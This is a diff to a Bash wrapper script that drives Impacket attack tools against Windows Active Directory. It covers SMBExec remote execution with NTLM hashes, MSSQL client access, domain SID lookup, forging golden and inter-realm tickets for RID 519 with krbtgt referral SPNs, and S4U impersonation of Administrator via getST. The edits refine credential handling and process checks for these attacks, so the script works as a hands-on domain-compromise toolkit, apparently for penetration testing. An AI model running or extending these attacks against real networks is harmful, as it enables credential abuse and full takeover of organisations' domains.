@@ -233,7 +233,7 @@ run_impacket_smbexec() {
         echo "Username, NTLM hash, and target IP address must be set before running Impacket SMBExec command."
         return 1
     fi
-    if pgrep -f "smbexec.py .*$target_ip"; then
+    if pgrep -f "smbexec.py .*$username.*$target_ip"; then
         echo "Impacket SMBExec is already running, please stop it first."
         return 0
     fi
@@ -262,8 +262,17 @@ run_impacket_mssqlclient() {
             impacket_additional_options+=" -file query.sql"    
         fi
     elif pgrep -f "mssqlclient.py .*$target_ip"; then
-        echo "Impacket MSSQLClient is already running, please stop it first."
-        return 0   
+        if [[ ! -z $username ]]; then
+            echo "Checking if Impacket MSSQLClient is already running for user $username on target $target_ip..."
+            local test_string=${username%\$}
+            if pgrep -f "mssqlclient.py.*$test_string.*$target_ip"; then
+                echo "Impacket MSSQLClient is already running for user $username, please stop it first."
+                return 0                
+            fi
+        else
+            echo "Impacket MSSQLClient is already running for target $target_ip, please stop it first."
+            return 0
+        fi
     fi
     run_impacket "impacket-mssqlclient" "$1"
 }
@@ -398,16 +407,31 @@ get_domain_sid() {
         echo "Target DC is not specified."
         return 1
     fi
+    local target_username=$2
+    if [[ ! -z $target_username ]]; then
+        local username="$target_username"
+    fi
+    local target_password="$3"
+    if [[ ! -z $target_password ]]; then
+        local password="$target_password"
+    fi
+    
     if [[ -z $domain ]]; then
         echo "Domain is not specified."
         return 1
     fi
-    if [[ -z $username ]] && [[ -z $password ]]; then
-        echo "Username and password are not specified."
+    if [[ -z $username ]]; then
+        echo "Username not specified."
+        return 1
+    fi
+    if [[ -z $password ]] && [[ -z $ntlm_hash ]]; then
+        echo "Password or NTLM hash must be specified."
         return 1
     fi
     target_ip="$target_dc"
-    run_impacket_lookupsid | grep -i "Domain SID is" | awk '{print $NF}'
+    output_sid=$(run_impacket_lookupsid | grep -i "Domain SID is" | awk '{print $NF}')
+    echo "Output SID = $output_sid"
+    echo $output_sid
 }
 
 perform_golden_ticket() {
@@ -464,17 +488,23 @@ perform_generic_ticket () {
     fi
     if [[ -z $target_rid ]]; then
         target_rid=519
-    fi    
-    target_domain_sid=$(get_domain_sid "$target_domain_fqdn")
+    fi        
+    if [[ -z $target_domain_sid ]]; then
+        get_domain_sid "$target_domain_fqdn" "$target_domain_username" "$target_domain_password"
+        target_domain_sid=$output_sid
+    fi
     if [[ -z $target_domain_sid ]]; then
         echo "Failed to obtain target domain SID."
         return 1
     fi
-    domain_sid=$(get_domain_sid "$domain_fqdn")
+    echo "Target domain SID = $target_domain_sid"
+    get_domain_sid "$domain_fqdn"
+    domain_sid=$output_sid
     if [[ -z $domain_sid ]]; then
         echo "Failed to obtain domain SID."
         return 1
     fi
+    echo "Domain SID = $domain_sid"
     local spn_option=""
     if [[ $target_nthash_type == "referral" ]]; then
         spn_option="-spn \"krbtgt/$target_domain_fqdn\""
@@ -492,7 +522,7 @@ perform_generic_ticket () {
         admin_ccache=$target_username_local.ccache
         echo "Admin ccache = $admin_ccache"
     fi
-    export KRB5CCNAME="$admin_ccache"
+    KRB5CCNAME="$admin_ccache"
     username="$target_username_local"
     domain=$target_domain_fqdn
     target_ip=$target_dc
@@ -535,8 +565,13 @@ run_impacket_getST() {
         target_impersonate_username="Administrator"
         echo "Target impersonate username not set for getST. Defaulting to Administrator."
     fi
+    if [[ -z $ntlm_hash ]]; then
+        if [[ ! -z $password ]]; then
+            local ntlm_hash=$(generate_ntlm_hash "$password")
+        fi
+    fi        
     local domain="$domain_fqdn"
-    local target_ip=""
+    target_ip=""
     run_impacket "impacket-getST" "-spn $target_spn -impersonate $target_impersonate_username"
     local st_ccache="$target_impersonate_username@$target_spn@${domain_fqdn^^}.ccache"
     st_ccache=$(echo "$st_ccache" | sed -E 's/\//_/g')
@@ -547,6 +582,9 @@ run_impacket_getST() {
         echo "Failed to obtain ST ccache."
         return 1
     fi
+    target_ip=$(echo "$target_spn" | cut -d'/' -f2 )
+    echo "target_ip = $target_ip"
+
 }
 
 run_impacket_constrained_delegation() {
